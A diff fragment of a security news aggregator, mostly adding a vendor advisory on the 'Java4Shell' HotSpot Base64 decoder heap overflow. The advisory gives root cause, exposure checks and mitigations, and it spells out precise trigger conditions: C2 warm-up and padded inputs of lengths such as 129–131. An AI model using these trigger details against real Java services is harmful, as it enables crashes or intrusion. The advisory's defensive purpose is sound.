-The attacker then sends valid decodes until the server compiler compiles the fast path, then the bad input: 64 valid characters and one =, or 128 and one = on older 17 builds.
-
-The target must pass the gates in the source. The JVM must see avx512_vbmi and avx512bw with UseAVX=3, the intrinsic must be on, and on 17u the input must be longer than 128 characters.
-
-The stub’s tail handling goes wrong. The next section walks through it.
-
-On a fixed build, or with the intrinsic off, nothing happens. Otherwise, 62 or 63 bytes land past the destination array on the Java heap.
-
-Vulnerability researchers mentioned that they groomed the heap (G1 regions, thread-local allocation buffers) to turn that write into code execution. Unsuccessful exploitation will lead to a denial-of-service condition on the endpoint.
-
-This remote code execution chain has only been mentioned as achieved by the vulnerability researchers. Nobody has reported it in the wild yet.
-
-Tracing Java4Shell to Its Root Cause
-
-Based on the jdk17u source at the fix commit, HotSpot generates the stub in generate_base64_decodeBlock (it shows up as implDecode at runtime), and C2 calls it from java.util.Base64$Decoder.decode0 once that method is hot. JDK-8268276 added the AVX-512 decoder in JDK 18 and JDK-8296735 backported it to 17.0.6, so 17.0.5 and older are clean.
-
-The whole vector decoder sits inside if (VM_Version::supports_avx512_vbmi() && VM_Version::supports_avx512bw()). Without both features HotSpot only builds the scalar 4-character loop, which is fine. 17u has no AVX2 decoder; the AVX2 tables in that file are for encoding. MIME input goes straight to the scalar loop. Basic and URL input take the vector path once it’s longer than 128 characters.
-
-The vector code decodes 64 characters a pass, and L_finalBit handles the last 1 to 63. Before the fix, a tail of 1 to 3 characters ending in = gave an output size of 0, and the padding step subtracted 1 from it. The output mask then came from bzhiq with an index of -1. bzhiq only reads the low 8 bits of the index, so -1 became 255, nothing got cleared and the mask stayed all ones. The final masked store wrote a full 64 bytes where it should have written none.
-
-The exact trigger condition on 17u follows from the control flow. The input must be longer than 128 characters and go through the basic or URL decoder, since MIME goes to the scalar loop. Inputs of 256 characters or more run through 256-character passes, then everything runs through 64-character passes, so the tail left at L_finalBit is the length modulo 64. Every character in those passes must be valid Base64; a = or any other bad character inside a pass makes the stub exit early and hand the rest to Java. The tail must be 1 to 3 characters ending in =, and any non-padding character in it must also be valid. Put together, the bad lengths are 64k + 1 to 64k + 3 for k of 2 or more: 129 to 131, 193 to 195, 257 to 259 and so on. Legitimate padded Base64 always has a length that’s a multiple of 4, so none of these inputs is valid anyway. Unpadded values such as JWT segments can have other lengths, but they never end in =. That makes length modulo 64 plus a trailing = a tighter hunting signal than “not a multiple of 4”.
-
-The fix, JDK-8393212, adds four lines at L_finalBit: if fewer than 4 characters remain, jump to L_bruteForce, the scalar path. The commit title is “Base64 optimization improvements”, which tells you nothing.
-
-The fix closes the underflow and causes no other change. The new check runs before the stub computes either the input mask or the output size. With 4 or more characters left, the output size starts at (length / 4) × 3, which is at least 3. Padding takes off at most 2, so the size stays at 1 or more and bzhiq always gets a valid index. A tail made only of = fails the validity check and drops to the scalar loop. Tails of 1 to 3 characters never reach the vector code at all. I checked memory safety only. I didn’t check whether the stub decodes every odd-length tail of 4 to 63 characters correctly, and the fix doesn’t touch that logic.
-
-No CWE is assigned yet. I’d file it as an integer underflow (CWE-191) that causes an out-of-bounds write (CWE-787). Windows x64 gets the same vector code; the function only differs in how it reads its arguments there. I’ve only read the 17u source. Calif’s shorter trigger on newer lines suggests a lower threshold than 128 characters there, but I haven’t confirmed it.
-
-Confirm Exposure From Inside the Java Runtime
-
-A JVM is exposed only when all four of these conditions are true:
-
-It runs on an x86-64 CPU with avx512f, avx512bw, avx512vbmi and bmi2. That covers Intel Ice Lake, Sapphire, Emerald and Granite Rapids, and AMD Zen 4 and newer. Skylake-SP and Cascade Lake have AVX-512 but no VBMI.
-
-It’s OpenJDK 17.0.6 or later, or 18 to 27, below the fixed builds. Oracle’s 8u511 Enterprise Performance Pack counts too, because it ships a 17-based VM.
-
-UseAVX=3 and UseBASE64Intrinsics=true, which are the defaults on those CPUs.
-
-Attacker input reaches the basic or URL decoder in java.util.Base64. Basic auth and JWT parsing do this before login.
-
-A quiet service isn’t safe. The attacker warms up C2 with valid decodes first.
-
-The OS doesn’t change the bug. Windows x64 gets the same generated code as Linux, though only Linux has public testing.
-
-I wouldn’t rely on /proc/cpuinfo. It doesn’t exist outside Linux, and an empty result looks like “not affected”. Ask the JVM what it sees instead, on any OS: java -Xlog:os+cpu -version 2>&1 | grep -oE ‘avx512f|avx512bw|avx512_vbmi|bmi2’ | sort -u java -XX:+PrintFlagsFinal -version 2>/dev/null | grep -E ‘ (UseAVX|UseBASE64Intrinsics) ‘
-
-All four flags, UseAVX = 3 and UseBASE64Intrinsics = true mean that runtime is exposed. Run the check with each java binary on the host, since each runtime reports its own settings.
-
-Turn the intrinsic off with -XX:-UseBASE64Intrinsics and restart the JVM. With that flag HotSpot never generates the stub, which I confirmed in the source and on a live JVM. Oracle hasn’t published it as a workaround.
-
-Control
-
-Impact
-
-Trade-off
-
--XX:-UseBASE64Intrinsics
-
-Low
-
-Base64 decoding falls back to plain Java and runs slower. No one has published a number
-
--XX:UseAVX=2
-
-High
-
-Also stops it, since the VBMI decoder never gets built, but it drops every AVX-512 optimization. ARM64 JVMs won’t start with it
-
-Move to non-VBMI or ARM hosts
-
-High
-
-Migration work, and a reschedule back onto a VBMI node re-exposes you
-
-Skip -XX:DisableIntrinsic=_base64_decodeBlock. Upwind reports it fails unless you also pass -XX:+UnlockDiagnosticVMOptions.
-
-CISA’s alert also suggests validating Base64 at the application boundary, enforcing input-size limits and limiting unauthenticated access. Boundary validation helps if it rejects padded input whose length isn’t a multiple of 4 before the decoder runs. Size limits won’t: the trigger is 65 characters on newer lines, shorter than most Basic-auth and JWT values. Limiting unauthenticated access works, but it means network ACLs or a VPN in front, because the vulnerable decode happens before login.
-
-Mitigate Java4Shell with TruRisk Eliminate
-
-For Qualys customers, the Java4Shell mitigation is available now with TruRisk Eliminate on Linux and Windows hosts, linked to QIDs such as 389494. As additional QIDs are released for different operating systems, we will test them and add support. The Cloud Agent runs it on the hosts you pick. Before it changes anything, it checks that the host has an AVX-512 VBMI CPU and an affected Java runtime, so hosts that can’t hit the bug are left alone. On the hosts that can, it adds -XX:-UseBASE64Intrinsics to JAVA_TOOL_OPTIONS and keeps whatever value was already there.
-
-The setting takes effect when each JVM restarts, so plan restarts with the application owners. Windows services pick it up after a host reboot. After the change, the agent reports every running Java process with its effective setting, worked out in the order HotSpot applies options. A JVM it can’t read shows up as unknown, so you know where to look instead of assuming it’s covered.
-
-Rollback is one click in the console and restores the previous value. The mitigation doesn’t reach containers; set the flag in the image or pod spec for those. Treat it as a bridge to the patched builds, since Oracle hasn’t published the flag as a workaround.
-
-Code execution is not the only outcome. A successful exploit chain can read Java heap memory before it runs any attacker code. That memory can hold private keys, tokens, and personal data. CISA also warns that crafted input can crash the JVM, so availability is at risk too. Java clients are exposed as well. The researchers report a client-side exploit in which a Java program is compromised simply by connecting over TLS to a malicious server.
-
-Frequently Asked Questions (FAQ)
-
-What is Java4Shell (CVE-2026-114938)?Java4Shell is a heap out-of-bounds write in the AVX-512 Base64 decoder of the HotSpot JVM on x86-64. A malformed Base64 value can make the decoder write 62 or 63 bytes past the end of an array on the Java heap. Researchers turned that into pre-authentication remote code execution in Keycloak, Jira, Confluence, Artifactory, Jenkins and PingFederate.
-
-Which Java versions are affected by Java4Shell?OpenJDK 17.0.6 and later, and versions 18 to 27, are affected below the fixed builds. Oracle’s 8u511 Enterprise Performance Pack is also affected because it uses a 17-based VM. Oracle released the fixed builds on November 17, 2026: 17.0.21.1, 21.0.13.1, 25.0.5.1, 27.0.1.1 and 8u513-perf. Vendor builds that include fix JDK-8393212 are also safe. Java 8 standard and Java 11 are not affected.
-
-Is Java4Shell being exploited in the wild?No exploitation in the wild had been reported as of November 17, 2026. Remote code execution has only been demonstrated by researchers. CISA issued an alert the same day urging organizations to patch now.
-
-How do I know if my Java runtime is exposed to Java4Shell?A Java runtime is exposed only when all four conditions are true. It runs on an x86-64 CPU with AVX-512 VBMI. It’s an affected version. UseAVX=3 and UseBASE64Intrinsics are on, which are the defaults on those CPUs. And attacker input reaches the Basic or URL Base64 decoder. Check by asking each Java binary what it sees, not by reading /proc/cpuinfo. ARM64 is not affected.
-
-How can I close the Java4Shell vulnerability if I can’t patch yet?You can mitigate it by starting the JVM with -XX:-UseBASE64Intrinsics and restarting it. With this flag, HotSpot never generates the vulnerable code. Oracle hasn’t published it as an official workaround, so treat it as a bridge until you can patch.
-
-How do I mitigate Java4Shell with TruRisk Eliminate?Apply -XX:-UseBASE64Intrinsics with TruRisk Eliminate through the Qualys Cloud Agent. It automatically targets only Linux and Windows hosts that have an AVX-512 VBMI CPU and an affected Java runtime. It keeps existing JAVA_TOOL_OPTIONS values, reports the effective setting for every running Java process and offers one-click rollback.
 
 ### [The Good, the Bad and the Ugly in Cybersecurity - Week 47 (2026)](https://www.sentinelone.com/blog/the-good-the-bad-and-the-ugly-in-cybersecurity-week-47-8)
 2026-11-20 · SentinelOne Blog · SentinelOne
@@ -31940,6 +32687,9 @@ Coordinate safeguard requirements and enforcement with deployment partners, and 
 
 ### [Accenture awarded $61M DOE OCIO IM-60 Application support task](https://news.google.com/rss/articles/CBMijwFBVV95cUxNay1zTzhnV3VJamo0QjFMN21sMUpJZWlHekNVMzF0ZGhyLXh3ZzNBMzdEX0xCMFlJYUZYQ1JnRzBubE1pN2laUHlOZy1UMktYWTI0a0ItSElkaGdFOEV6MndYSjhmaUxxWFNZbUxqZXd2SV9HaU1HTnZXTUJldWVSZmE4LTNhVkFBZXpodWRSOA?oc=5)
 2026-11-20 · Google News: Accenture · Accenture
+
+### [Who is Kirsten Davies, Trump’s new cyber chief?](https://news.google.com/rss/articles/CBMimgFBVV95cUxObklGZTlzS182WTJFWWM0UmNRMUN1NDg4NnlZNGJJdXhOVE1HdGdra3lpQ2VaM2VOWmo0c19pUUtsZUcwSEU3eURVN3IySDlGLVVSay1fc3M4ckdsOVhSUG1hdmZxaERqY3VDTHVfbG4zekt6c3RmWnYyTDRrNF90Y0tDV1Zmc0ROMXN0QnRXRnB5Smp3d0M0WEN30gGfAUFVX3lxTE1udmM5c2NjbS1LZ3U1YWpVWWdDVmlBTk8tSHNlZ1ZKXzVPeEZ5czcyYWFybHhvMmRhaTFtWS1ZWmdBVndibjlkTDhEQUlPOERLSGM3RHhPc2IwMFBma3N0SXFEZWNUYXdxTWd0bGszRFpNdTdzekZWcGdtSlZ6bTVFUWxsWjVNdzNCWVBDOHZ3a2F4WkNPenpFLV9WaDJGTQ?oc=5)
+2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Booz Allen Hamilton (BAH) Stock May Trade At A 41% Discount To Cash Flow](https://news.google.com/rss/articles/CBMimgFBVV95cUxQRENZV3JYSi1EWlM1QzcyVmZpUE5hQ2JBdWZLc0VHellHa1lCNWlMYW51Vy12ZkRCV0RHVmx3MmZ3T0xRNnNFTldZa2pFT20xVnJYRmc2X3R1aWQ2VXVBaENwZFN6ZFcteE1xSXNZckljZFZnWU1fV1JVY3owb1cxREFhR3U5VDNLM1k3X0JQNGVTMGgtR2s2V2RB?oc=5)
 2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -32611,57 +33361,6 @@ The verifier system service has already been rolled out to Google-certified devi
 ### [Cold Relic: What you need to know](https://www.fortra.com/blog/cold-relic-what-you-need-know)
 2026-11-19 · Graham Cluley
 
-### [What Is Preemptive MDR? A Guide For Security Leaders](https://www.rapid7.com/blog/post/dr-what-is-preemptive-mdr-security-leaders-guide)
-2026-11-19 · Rapid7 Blog · Rapid7
-
-> How exposure context and proactive threat hunting inform MDR By combining information about assets, vulnerabilities, business criticality, and attacker behavior, preemptive MDR...
-
-When an MDR provider contains a compromised endpoint, your team needs to know whether the weakness that enabled the attack exists elsewhere and who is responsible for addressing it. Without that follow-through, the immediate incident may be resolved while another attacker still has a way in.
-
-Preemptive managed detection and response (MDR) is Rapid7's approach to connecting exposure context, threat intelligence, AI-assisted investigation, and human expertise. It supports proactive cybersecurity by helping teams prioritize weaknesses before exploitation, investigate threats with a clearer understanding of risk, and use their findings to strengthen defenses.
-
-How does preemptive MDR differ from traditional MDR?
-
-Managed detection and response provides security specialists who monitor, investigate, and respond to threats around the clock. Many services also include proactive threat hunting and recommendations to improve security.
-
-Preemptive MDR connects that work more directly to what makes an organization vulnerable. When analysts investigate suspicious activity on a server, knowing that it is internet-facing, supports a critical application, and has a vulnerability under active exploitation helps them assess urgency and determine where to look next.
-
-In Rapid7’s model, exposure findings inform investigation and remediation priorities, while investigations reveal weaknesses that need attention. Security leaders gain a clearer connection between the threats their provider handles and the conditions their organization needs to address.
-
-Within a broader preemptive cybersecurity strategy, MDR connects exposure information with the people investigating and responding to threats. The aim is to reduce opportunities for compromise and intervene before an attack causes harm, while retaining the expertise to contain and recover from incidents.
-
-How exposure context and proactive threat hunting inform MDR
-
-By combining information about assets, vulnerabilities, business criticality, and attacker behavior, preemptive MDR helps teams decide which weaknesses require action first. Exposure context also informs targeted hunting and the investigation of suspicious activity.
-
-Consider a hypothetical organization running an internet-facing application affected by a newly disclosed vulnerability. The security team needs to establish whether the vulnerable software is present, what the application supports, and whether attackers are exploiting the weakness.
-
-Those findings can guide remediation priorities and targeted hunting for signs of compromise. If suspicious activity appears, analysts investigate it with an understanding of the affected system and the potential route an attacker could take through the environment.
-
-Depending on the evidence, the response may involve containing a system, examining related accounts, or expanding the investigation to other assets. The organization’s remediation teams also need clear recommendations about the underlying exposure.
-
-What the investigation reveals then feeds back into detection rules, hunting priorities, and response procedures. This gives leaders a way to track an identified risk through investigation, action, and outstanding work, with clearer ownership at each stage.
-
-What role does AI play in preemptive MDR?
-
-Before analysts can assess a potential threat, they often need to retrieve logs, examine user activity, and connect evidence across several systems. AI can accelerate this work by gathering and correlating information for review.
-
-Agentic investigation capabilities can perform elements of that process in parallel, test possible explanations, and organize findings. Their usefulness depends on the available data: missing identity activity or asset information can leave gaps in the account of what happened.
-
-Rapid7’s approach keeps human expertise central to validation and response decisions. Analysts assess the evidence alongside the organization’s priorities and the consequences of an action, including whether isolating a system could interrupt a critical service.
-
-What to look for in a preemptive MDR provider
-
-When evaluating a service described as preemptive, ask the provider to show how exposure information changes its work. A redacted investigation should make clear what analysts knew about the affected asset, how that influenced their reasoning, and which actions followed.If an investigation identified a weakness, was it assigned to an owner and addressed? Did the findings change detection coverage or future priorities? Where AI contributed, the provider should explain its role and the oversight applied.
-
-Incident response remains part of the requirement. Rapid7 MDR includes unlimited incident response alongside exposure-informed defense and AI-assisted investigation, supporting containment, detailed analysis, and threat eradication.
-
-Agree on responsibilities before that support is needed. Establish which actions the provider can take, when customer approval is required, and who owns remediation. Those arrangements determine how findings become action, particularly when taking a system offline carries business consequences.
-
-Once the service is operating, review progress through specific cases: exposures addressed before exploitation, threats contained, and weaknesses closed after investigation. Ask to see the evidence behind those outcomes and any work still outstanding, so your team can judge where risk has changed and where further attention is needed.
-
-Explore Rapid7 MDR to see how exposure-informed defense, AI-assisted investigation, and expert response work together.
-
 ### [Detecting Timeroasting the Hard Way](https://www.huntress.com/blog/detecting-timeroasting)
 2026-11-19 · Huntress Blog · Huntress
 
@@ -33130,9 +33829,6 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 
 “The principles that make up the foundation of a good security program for securing human identities – just-in-time provisioning, least privilege, good credential hygiene and authentication – have to be applied to our new AI colleagues as well."
 
-### [REG - NCC Group PLC - Notice of Full Year Results](https://news.google.com/rss/articles/CBMivgFBVV95cUxNY3VwYTFKMW91RFV2MDZzNXYtdmlZZUZZeUN0TlhLdnJhUk5jM24xWDc1V045MzlyX1N1SDRBWWxIdDUxQ1hrWXJTSVRhWF91azRSTl9DcXFDeXBjNEFUUTNITHk2aUVDZnFEb2FCak0zMmhjUnBjTnhLdDNweTdLRzhOdlctTlZ1eFRpN1lqUlh6NWZEcUJ3ZU1IWi1EOXJ4YVE2b0JMeU1NcDFING8xcU1sWjlHaVgxOXRZZlBn?oc=5)
-2026-11-19 · Google News: NCC Group · NCC Group
-
 ### [SonicWall urges customers to replace Gen 6 firewalls now](https://news.google.com/rss/articles/CBMilAFBVV95cUxOTGJBeUxSc2Q0OWV6LUZtdVJpckFFNEZLMGRLUWhEMjJuMDNwUmhiQkdSaEVVSVR1c3JwSVl5eGdYV0lLc0NWci1rUUVsSmFad0Q5WGtZQWNDQWN1VE9MRjUxWV9RV1RDRGtraFBoQk8wUDdETjBVTGxSTVNqSk5CWWFISUd3VEVmV3pKNFJablVEd2JW?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
 
@@ -33145,14 +33841,17 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 ### [PwC invests 100M+ to train 85,000 employees for AI](https://news.google.com/rss/articles/CBMiiAFBVV95cUxNRXhoUS16N1FHWjdSdUd3N1hLdzgtS0hPWEZSSEpBc1Fqb0xRbW5FN3cxTFMybmUzZXF5WUtfa0p1bWhvQm9ieVI2QkhhbWQ0Mkx5N0JZcnNiU19Gb2NacWdPTWxpZERjNWVBbmZSSFF1a0IxX0xpQTJuV1RmVDJKZ0JvTjVfN0U0?oc=5)
 2026-11-19 · Google News: PwC · PwC
 
+### [REG - NCC Group PLC - Notice of Full Year Results](https://news.google.com/rss/articles/CBMivgFBVV95cUxNY3VwYTFKMW91RFV2MDZzNXYtdmlZZUZZeUN0TlhLdnJhUk5jM24xWDc1V045MzlyX1N1SDRBWWxIdDUxQ1hrWXJTSVRhWF91azRSTl9DcXFDeXBjNEFUUTNITHk2aUVDZnFEb2FCak0zMmhjUnBjTnhLdDNweTdLRzhOdlctTlZ1eFRpN1lqUlh6NWZEcUJ3ZU1IWi1EOXJ4YVE2b0JMeU1NcDFING8xcU1sWjlHaVgxOXRZZlBn?oc=5)
+2026-11-19 · Google News: NCC Group · NCC Group
+
+### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
+2026-11-19 · OpenAI Blog
+
 ### [AI readiness assessment: governance and controls for scale](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNMk5OQnlVZlhYbVozTzRRVEtVN19PQkUwVlVwYzdLRXJIZEFuTXNyZG44Q3d3SWpHNGcyOUVldm1GRmljUS10dlpGZGNNZk1SekoyN3N5MVUtT0l6c3p2clFyLXplQklxdDhGdGNhMm9MOXlrSlVhV3I1cVZaNEROYVhoQmZXa1BHUjFVTk9qS0ptcmxaRVkzcjBwdWJNWWVMSEh2NDBmZkFPMHM?oc=5)
 2026-11-19 · Google News: EY · EY
 
 ### [Craig Chambliss of Neurelis recognized as Entrepreneur Of The Year® 2026 National Overall Award Winner](https://news.google.com/rss/articles/CBMi2wFBVV95cUxNVUdxRWdPOVNfQXJuY3Vpa0xvZEtsbTVDai14akZMQV85cGZKamxsRFJCUXhCT3lBdm8xdEdqTG91aDJUS08zUEhJQ2YwZ3pWenZ2eG1iaG9NWUlfZU8tRkhiZkk0eHdvNElUazBpaGItdG5OM0JyTkNuN0VudklRd1hYSGhleG1OTDcySm1lNjF3dUNYMm82Vm5ZbVhBZTE5MnlSRjNTOFRzZ3pmamc3MEo1WFdQSVh2eWRXc2haa2hLWkFyQWlTWXl5UHFacVk3WEMtQnl6bncweEU?oc=5)
 2026-11-19 · Google News: EY · EY
-
-### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
-2026-11-19 · OpenAI Blog
 
 ### [Why the Harness Matters: Early Lessons From the Evo Code Scanning Agent Preview](https://snyk.io/blog/why-harness-matters-evo-code-scanning-agent/)
 2026-11-19 · Snyk Blog · Snyk
@@ -34749,175 +35448,6 @@ The examples distinguish a casual “yes, tell me” from a more courteous equiv
 
 For more on pronunciation cues, personality, greetings, and interruption behavior, see the GPT-Live prompting guide. The voice agent evaluation guide covers how to turn your listening cases into a repeatable evaluation as you change voices, prompts, or models.
 
-### [An updated Clairic and Clairic-flash are now open-weight, from the new Workers AI Superintelligence team](https://blog.cloudflare.com/open-clairic/)
-2026-11-18 · Cloudflare Blog · Cloudflare
-
-> Promotional pricing on Clairic for a limited time When we first launched our preview endpoint of Clairic at @cf/cloudflare/clairic, we hosted the 9B variant as it was faster and...
-
-Cloudflare has become a neolab. We’re building our own frontier AI models for our customers and the open-source community.
-
-Today, we’re announcing two open-weight model releases:
-
-We’re introducing an updated version of Clairic. Since the preview, we’ve improved extraction from complex documents including images and PDFs (new!), with more reliable handling of tables, lists, and dates, and better grounding of answers in the source material.
-
-We’re introducing Clairic-flash, a lighter, faster version of Clairic that delivers strong extraction and prediction performance in a compact, 9-billion-parameter model.
-
-Both extraction models are hosted on Workers AI and full open weights are available on Hugging Face.
-
-We’re also excited to re-introduce ourselves as the Workers AI superintelligence team, the frontier AI research team behind Clef, Clairic, and lots more in the works. This team is working quickly to push the AI frontier and build useful models for Cloudflare’s customers and the open source community.
-
-A new version of Clairic: redesigned after the preview release
-
-Since announcing Clairic in preview, we have received a ton of use cases and helpful feedback on how customers wanted to use an extraction model. We heard about use cases ranging from extracting data from images like receipts to reading values from support tickets. We knew that we wanted extraction to be the clear focus for the model, so it had to excel at reading from unstructured data.
-
-We decided to go back to the drawing board with Clairic and redesigned our architecture, differentiating this new version of Clairic from our preview release. For ordinary text and number extraction fields, we now use parallel slot autoregressive generation instead of a single forward pass. Each field uses the tokens it has already written to choose its next token, then stops at its own end marker. All the fields advance together in the serving batch, still giving lightning-fast latency per request. This boosted our accuracy in extraction for both text and images, and the trade-off in accuracy offsets the small latency cost. For computation, estimation, and extraction use cases, we trained special heads that can handle estimates, forecasts, durations, calculated dates, and explicit arithmetic.
-
-Although the model architecture evolved, we kept the parts of the typed API interface that make the answers useful: confidence scores, character spans, and probabilities are still intact with every request. The model is still incredibly fast and cheap. From the evals below, you can see how our newer versions of Clairic have greatly improved on extraction across text, images, PDFs, and more.
-
-Eval
-
-Clairic-preview
-
-Clairic
-
-Clairic-flash
-
-D1.2 + OCR
-
-ScaleDown
-
-Fresh text fields, 96 requests
-
-295/336
-
-335/336
-
-328/336
-
-304/336
-
-259/336
-
-Internal eval (mchen) - mixed-input fields, 36 requests
-
-207/226
-
-221/226
-
-213/226
-
-116/226
-
-156/226
-
-Tracked customer assertions, 139 request shapes
-
-1,033/1,263
-
-1,263/1,263
-
-973/1,263
-
-653/1,263
-
-Synthetic receipt fields in text and images
-
-369/576
-
-576/576
-
-397/576
-
-280/576
-
-There are no public extraction benchmarks yet, but we ran our internal evals for other emerging extraction models on the market, such as Liquid AI’s D1.2 (pipelined with Apple Vision for optical character recognition) and Scaledown’s Extract. Our Clairic models excel across extraction use cases, but take these evals as directional guidance since they are self-reported. We wanted to show an illustrative picture of how Clairic is performing across generalized extraction use cases and celebrate the fact that other companies are releasing extraction models as well — confirming our original hypothesis that extraction was a pain point for LLM users because of the cost, latency, and accuracy.
-
-But is it fast?
-
-We ran latency tests for Clairic and Clairic-flash, measuring complete HTTP response from a self-hosted server, including all fields in the request. Even with the redesigned architecture, you can expect responses in under one second — much faster than typical LLM responses for similar workloads.
-
-Eval set
-
-Requests per model
-
-Clairic p50 / p95
-
-Clairic-flash p50 / p95
-
-Fresh text fields
-
-96
-
-358 / 736 ms
-
-155 / 328 ms
-
-Fresh image fields
-
-48
-
-453 / 976 ms
-
-305 / 605 ms
-
-Commercial leases
-
-180
-
-691 / 803 ms
-
-379 / 519 ms
-
-Loan pricing
-
-600
-
-395 / 407 ms
-
-188 / 192 ms
-
-Traffic forecasting
-
-114
-
-532 / 585 ms
-
-243 / 261 ms
-
-Expense audit, development
-
-60
-
-632 / 742 ms
-
-393 / 512 ms
-
-Better extraction for images and PDFs
-
-In our preview blog post, Clairic read a photo of a receipt. Now the Clairic family of models can read PDFs too, so you can ask for the supplier, line items, and total in one request, even when they appear on different pages. You can include up to four images or PDF pages in total, and line items can come back as rows that keep each description, quantity, and price together. Due to Clairic’s new architecture, image reading accuracy has improved from 207 errors to 0 on our internal benchmarks, explicitly covering text and images.
-
-Promotional pricing on Clairic for a limited time
-
-When we first launched our preview endpoint of Clairic at @cf/cloudflare/clairic, we hosted the 9B variant as it was faster and easier to train, at the preview price of $0.10 per M input tokens. We’re now moving the 9B model to the @cf/cloudflare/clairic-flash endpoint and the 27B model will live at @cf/cloudflare/clairic.
-
-The 27B Clairic model will be priced at $0.24 per M input tokens, while the 9B Clairic-flash model will be priced at $0.10 per M input tokens. Although the model does technically generate output tokens, we decided to keep the System One pricing principles and are only charging on input tokens: we eat the cost of the output token generation.
-
-In order to make this a seamless swap, we’re offering a promotional discount on Clairic — until December 1, 2026, both Clairic and Clairic-flash will cost $0.10 per M input tokens. This means you get to try out the higher quality variant of Clairic at the same price. If your applications are hooked up to the Clairic endpoint that we released in preview, you will automatically benefit from the better extraction capabilities of our new model, which we’re rolling out in place.
-
-If you’d like to move more cost-sensitive workloads to the cheaper 9B Clairic-flash variant, we encourage you to do so. On December 1, we’ll be ending the promotional discount for Clairic and pricing will resume at $0.24 per M input tokens instead of the discounted $0.10 per M input tokens.
-
-Clairic and Clairic-flash (new) are open-weight
-
-Both Clairic models are now open-weight on Hugging Face as well. We have seen an outpouring of experiments and tuned models from our release of Clef, and we’re happy to continue supporting teams and research with our open-weight release of Clairic.
-
-Our mission with these System One models is to help people augment their expensive LLM usage with smaller, faster, cheaper models that are purpose-built for a specific task. We hope that releasing these models open-weight encourages others to experiment and build on our ideas as well.
-
-Try them out
-
-Clairic and Clairic-flash are available on Workers AI as @cf/cloudflare/clairic and @cf/cloudflare/clairic-flash. The developer documentation has the full API schemas, which remain unchanged from our preview endpoint. We’re also publishing the open-weight releases for Clairic and Clairic-flash on Hugging Face.
-
-The team behind these models — the Workers AI superintelligence team — is just getting started, and growing fast to push frontier AI research at Cloudflare. Join us early and help shape what the superintelligence team becomes.
-
 ### [Cato CTRL Threat Brief on How Java4Shell Turns Base64 Decoding Into an Enterprise Risk](https://www.catonetworks.com/blog/cato-ctrl-threat-brief-on-how-java4shell-turns-base64-decoding-into-an-enterprise-risk/)
 2026-11-18 · Cato Networks Blog · Cato Networks
 
@@ -35436,20 +35966,14 @@ Only a continuous approach to risk monitoring and improvement will do, the NAO a
 
 “Whilst it has made good progress, the government must now put risk management at the heart of how it plans, spends and delivers, making sure that senior leaders are equipped to spot vulnerabilities early and to take well-manged risks to improve public services. This will become ever more important as more decisions and public spending are devolved.”
 
-### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
+### [How EY teams built a Client Zero model with IBM Apptio | EY - US](https://news.google.com/rss/articles/CBMikwFBVV95cUxNbmUtdWNBOWxOQTNVdVdxSEJfWWZZM0dKV05aSTdvTWJFNXFsVVAwMzZFY185TDRCRzhtRDU1am9lYVowTU1Bd2lMMWwtWk4wcXpabjlSWUx1SnlRMGg3MzJBVWMwaGxteWFpMUR1dXVUaVFIY3RnRVEtTjJyUmN3WUozMk8yemhLcTB5N1BnRktSdFk?oc=5)
+2026-11-18 · Google News: EY · EY
 
 ### [From Digital Access to Physical Disruption: The OT Playbook We Keep Seeing](https://news.google.com/rss/articles/CBMikwFBVV95cUxOcEFsdW9XWTBNR2piYjZ6Qm9ZZ1Y4VXlvWnZ0LUM5YzVGUm04MXVCYW1SMzZIT1BTWTNLNzlPNzJzZGJDS2VvRHFzbUxKV2NneTZaSk9LNmJOek1xNUx5RzJjandnZUZwUXg0NjFxbXcyX1BZT2FraVBTZWtqUk1WRXZ3aXgyU3dPam11bFBGTmtyZXc?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
-### [Mississippi Senator-elect Colom urges Nike to gift all US valedictorians](https://news.google.com/rss/articles/CBMiogFBVV95cUxOSlBMaFJsa25KanA2UEZaU04yRWhsdUJwNmh5UENoNllIRjlsMEFzenBCX182OHhWWDAzbnFFSUlKWm1zemVoejh0S3NYUWVmNDFJLUVMOUxQSUEwYVdUaERLOURsNjRPMVZ1aDRDS2xJbVN1REtTTk1YTHozbDFnNmJ5NkZRSmhKc3lSdU5tVGVkMnBzamhtU3psUUxxdHlQN3c?oc=5)
-2026-11-18 · Google News: SonicWall · SonicWall
-
-### [Accenture (ACN) Joins 40 Plus Organizations In AI Transparency Initiative](https://news.google.com/rss/articles/CBMilgFBVV95cUxPWFMzalRNNzNxZ3pvMi1rejJFUnZQLUNvQUpaZTZlT2lEOWxZT2doRVpBLXRvTll3UUM2d3o3SDduR19HOVRJM21MbTJyOXJFbERMRk1vc09SSFNMTUpraHRIU2E2U2hlVmRELWFOakU5SDhOQUs4Z2k3YU1jWmJ2bG1oQy04cGNNcHRueEVmaWFOeFNWY0E?oc=5)
-2026-11-18 · Google News: Accenture · Accenture
-
